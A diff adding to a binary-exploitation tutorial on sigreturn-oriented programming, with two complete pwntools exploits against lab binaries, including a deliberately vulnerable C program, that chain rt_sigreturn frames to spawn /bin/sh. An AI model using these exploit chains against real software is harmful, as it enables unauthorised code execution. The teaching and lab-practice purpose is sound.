@@ -73,13 +73,153 @@ frame.rip = syscall
 frame.rsp = 0              # Successful execve never returns to this stack.
 ```
 
-Run the complete exploit:
+### Full pwntools implementation
+
+`context.binary` selects the amd64 frame layout. `constants.SYS_execve` and `constants.SYS_rt_sigreturn` provide syscall numbers, `bytes(frame)` serializes the frame into the kernel's expected format, and `flat` packs everything into the overflow.
+
+Build the lab, then run this complete script or `labs/exploits/srop.py`:
 
 ```bash
-python3 labs/exploits/srop.py
+make -C labs bin/srop
 ```
 
-It prints `SROP_OK` through the resulting shell. The 0.2-second delay between the initial payload and the 15-byte write keeps two reads distinct for this pipe-based lab.
+```python
+#!/usr/bin/env python3
+from pwn import *
+
+context.binary = elf = ELF('./labs/bin/srop', checksec=False)
+io = process(elf.path)
+
+pop_rax = elf.sym.pop_rax_ret
+syscall = elf.sym.syscall_ret
+
+frame = SigreturnFrame()
+frame.rax = constants.SYS_execve
+frame.rdi = elf.sym.binsh
+frame.rsi = 0
+frame.rdx = 0
+frame.rip = syscall
+frame.rsp = 0  # Successful execve does not return to the old stack.
+
+payload = flat({
+    0x80: [
+        pop_rax,
+        0,          # First syscall: read(0, old RSI, old RDX).
+        syscall,
+        syscall,    # After a 15-byte read, RAX=15: rt_sigreturn.
+        bytes(frame),
+    ]
+})
+
+io.sendafter(b'SROP input:', payload)
+sleep(0.2)             # Keep the two pipe reads separate.
+io.send(b'A' * 15)      # read returns 15, selecting rt_sigreturn.
+io.sendline(b'echo SROP_OK; exit')
+
+output = io.recvall(timeout=3)
+print(output.decode('latin-1'), end='')
+assert b'SROP_OK' in output
+```
+
+The first read overflow returns to `pop_rax`. The next `syscall` performs a second read; its 15-byte result selects `rt_sigreturn`. The second `syscall` then loads `frame`, whose restored `RIP` reaches the same syscall instruction with `RAX=SYS_execve`.
+
+### Chaining two sigreturns with a C target
+
+The next binary has only one custom gadget and no embedded `/bin/sh` string. The first frame reads a second payload into a known writable address; the second frame executes the string staged there.
+
+```c
+#include <unistd.h>
+
+int gadget(void) {
+    asm("pop %rax; syscall; ret");
+}
+
+int main(void) {
+    char buf[16];
+    read(0, buf, 1024);
+}
+```
+
+Compile on x86-64:
+
+```bash
+gcc -o srop srop.c -fno-stack-protector -no-pie
+```
+
+The following is a complete local exploit. It does not use libc symbols or addresses:
+
+```python
+#!/usr/bin/env python3
+from pwn import *
+
+context.binary = elf = ELF('./srop', checksec=False)
+io = process(elf.path)
+rop = ROP(elf)
+
+# Do not use elf.sym.gadget: that points to the compiler-generated prologue.
+sigreturn = rop.find_gadget(['pop rax', 'syscall', 'ret']).address
+syscall_ret = rop.find_gadget(['syscall', 'ret']).address
+
+stage = elf.bss()
+bin_sh = stage + 0x100
+fake_stack = stage + 0x800
+offset = 24  # 16-byte buf + saved RBP in this unoptimized build.
+
+# Frame 2 executes the string written by frame 1.
+frame2 = SigreturnFrame()
+frame2.rax = constants.SYS_execve
+frame2.rdi = bin_sh
+frame2.rsi = 0
+frame2.rdx = 0
+frame2.rip = syscall_ret
+frame2.rsp = fake_stack + 0x100
+
+# NUL filler is raw input padding; read does not treat it as a terminator.
+# At fake_stack, ret enters another trigger and loads frame 2.
+stage2 = flat({
+    0x100: b'/bin/sh\0',
+    0x800: [
+        sigreturn,
+        constants.SYS_rt_sigreturn,
+        bytes(frame2),
+    ],
+}, filler=b'\0')
+
+# Frame 1 stages all of stage2 in known writable memory.
+frame1 = SigreturnFrame()
+frame1.rax = constants.SYS_read
+frame1.rdi = 0
+frame1.rsi = stage
+frame1.rdx = len(stage2)
+frame1.rip = syscall_ret
+frame1.rsp = fake_stack
+
+stage1 = flat({
+    offset: [
+        sigreturn,
+        constants.SYS_rt_sigreturn,
+        bytes(frame1),
+    ]
+})
+
+io.send(stage1)         # Satisfy main's original stack read.
+sleep(0.2)             # Do not let that read consume part of stage2.
+io.send(stage2)         # frame1's read copies this into .bss.
+io.sendline(b'echo SROP_OK; exit')
+
+output = io.recvall(timeout=3)
+print(output.decode('latin-1'), end='')
+assert b'SROP_OK' in output
+```
+
+The two-frame connection is:
+
+1. The overflow uses `sigreturn` with `RAX=15` to load frame 1.
+2. Frame 1 performs `read(0, stage, len(stage2))`. Its restored `RSP=fake_stack` pivots the stack into `.bss`.
+3. After `read`, `syscall_ret`'s `ret` reads `sigreturn` from `fake_stack`. The trigger sets `RAX=15` and loads frame 2.
+4. Frame 2 sets `RDI=bin_sh` and `RAX=SYS_execve`, then executes `/bin/sh`.
+
+The `0x100` and `0x800` offsets are layout choices, not constants required by SROP. Keep the structures separate and confirm that the entire region is writable with pwndbg's `vmmap`. Verify the saved-RIP offset for the actual compiler build. On a remote target, replace the sleep with protocol-based staging when prompts or markers are available.
 
 ### When SROP is useful
 
